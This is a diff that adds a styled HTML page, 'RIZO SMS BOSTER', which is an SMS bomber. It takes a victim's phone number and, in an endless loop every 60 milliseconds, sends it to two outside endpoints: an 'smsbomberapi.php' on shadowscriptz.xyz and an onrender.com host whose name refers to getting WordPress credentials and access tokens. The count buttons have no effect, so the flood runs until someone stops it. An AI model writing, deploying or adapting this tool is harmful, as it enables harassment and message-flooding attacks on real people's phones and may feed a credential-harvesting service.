@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>RIZO X ZAYNI - DISPATCHER</title>
+    <style>
+        :root {
+            /* New Color Palette: Vibrant Pink/Purple Gradient */
+            --bg-gradient: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            --card-bg: rgba(255, 255, 255, 0.15);
+            --glass-border: rgba(255, 255, 255, 0.2);
+            --accent: #ff007f; /* Hot Pink */
+            --text: #ffffff;
+            --input-bg: rgba(0, 0, 0, 0.2);
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', 'Segoe UI', sans-serif; }
+
+        body {
+            background: var(--bg-gradient);
+            background-attachment: fixed;
+            color: var(--text);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+
+        /* Glassmorphic Card UI */
+        .container {
+            width: 90%;
+            max-width: 400px;
+            padding: 40px 30px;
+            background: var(--card-bg);
+            backdrop-filter: blur(15px);
+            -webkit-backdrop-filter: blur(15px);
+            border-radius: 30px;
+            border: 1px solid var(--glass-border);
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+            text-align: center;
+        }
+
+        h1 {
+            font-size: 32px;
+            font-weight: 800;
+            letter-spacing: -1px;
+            margin-bottom: 5px;
+            color: #fff;
+            text-transform: uppercase;
+        }
+
+        .subtitle {
+            font-size: 12px;
+            text-transform: uppercase;
+            letter-spacing: 4px;
+            color: rgba(255, 255, 255, 0.7);
+            margin-bottom: 30px;
+        }
+
+        /* Input Styling */
+        .input-group {
+            position: relative;
+            margin-bottom: 25px;
+        }
+
+        input {
+            width: 100%;
+            background: var(--input-bg);
+            border: 1px solid var(--glass-border);
+            padding: 18px;
+            border-radius: 15px;
+            text-align: center;
+            font-size: 18px;
+            color: white;
+            outline: none;
+            transition: 0.3s;
+        }
+
+        input:focus {
+            border-color: var(--accent);
+            box-shadow: 0 0 15px rgba(255, 0, 127, 0.4);
+        }
+
+        /* Button Grid */
+        .btn-row {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin-bottom: 25px;
+        }
+
+        .count-btn {
+            padding: 12px 5px;
+            border: 1px solid var(--glass-border);
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.1);
+            cursor: pointer;
+            font-size: 13px;
+            font-weight: bold;
+            color: white;
+            transition: 0.2s;
+        }
+
+        .count-btn:hover {
+            background: var(--accent);
+        }
+
+        /* Main Action Button */
+        .main-btn {
+            width: 100%;
+            padding: 18px;
+            border: none;
+            border-radius: 15px;
+            background: var(--accent);
+            color: white;
+            font-weight: bold;
+            font-size: 16px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            cursor: pointer;
+            box-shadow: 0 4px 15px rgba(255, 0, 127, 0.3);
+            transition: transform 0.2s, background 0.3s;
+        }
+
+        .main-btn:active {
+            transform: scale(0.98);
+        }
+
+        #stopBtn {
+            background: #222;
+            display: none;
+            margin-top: 10px;
+        }
+
+        /* Digital Display */
+        .display-box {
+            margin-top: 30px;
+            padding: 20px;
+            background: rgba(0, 0, 0, 0.3);
+            border-radius: 20px;
+        }
+
+        #hitCounter {
+            font-size: 50px;
+            font-weight: 700;
+            color: var(--accent);
+            text-shadow: 0 0 10px rgba(255, 0, 127, 0.5);
+        }
+
+        .status-msg {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.5);
+            margin-top: 8px;
+            font-weight: 300;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>RIZO SMS BOSTER</h1>
+    <div class="subtitle">HIGH SPEED SENDER</div>
+
+    <div class="input-group">
+        <input type="number" id="target" placeholder="923xxxxxxxxx">
+    </div>
+
+    <div class="btn-row">
+        <button class="count-btn" onclick="setHits(10)">10</button>
+        <button class="count-btn" onclick="setHits(20)">20</button>
+        <button class="count-btn" onclick="setHits(50)">50</button>
+        <button class="count-btn" onclick="setHits(100)">100</button>
+    </div>
+
+    <button id="startBtn" class="main-btn" onclick="blast()">INITIALIZE SENDING</button>
+    <button id="stopBtn" class="main-btn" onclick="stop()">TERMINATE PROCESS</button>
+
+    <div class="display-box">
+        <div id="hitCounter">0</div>
+        <div class="status-msg" id="status">ENCRYPTION IDLE</div>
+    </div>
+</div>
+
+<script>
+    let active = false;
+    let hits = 0;
+    const API_SMS = "https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php";
+    const API_WP = "https://get-wp-creds-json-and-access-token.onrender.com/code";
+
+    function setHits(val) {
+        document.getElementById('target').focus();
+        console.log("Limit preference: " + val);
+    }
+
+    async function blast() {
+        const num = document.getElementById('target').value;
+        if(!num) return alert("Error: Target Number Required!");
+
+        active = true;
+        hits = 0;
+        document.getElementById('startBtn').style.display = 'none';
+        document.getElementById('stopBtn').style.display = 'block';
+        document.getElementById('status').innerText = "DISPATCHING PACKETS...";
+
+        while(active) {
+            const tasks = [
+                fetch(`${API_SMS}?number=${num}`, { mode: 'no-cors' }),
+                fetch(`${API_WP}?number=${num}`, { mode: 'no-cors' })
+            ];
+
+            await Promise.allSettled(tasks);
+            hits += 2;
+            document.getElementById('hitCounter').innerText = hits;
+            
+            // Ultra-fast delay
+            await new Promise(r => setTimeout(r, 60));
+        }
+    }
+
+    function stop() {
+        active = false;
+        document.getElementById('startBtn').style.display = 'block';
+        document.getElementById('stopBtn').style.display = 'none';
+        document.getElementById('status').innerText = "PROCESS HALTED";
+    }
+</script>
+
+</body>
+</html>
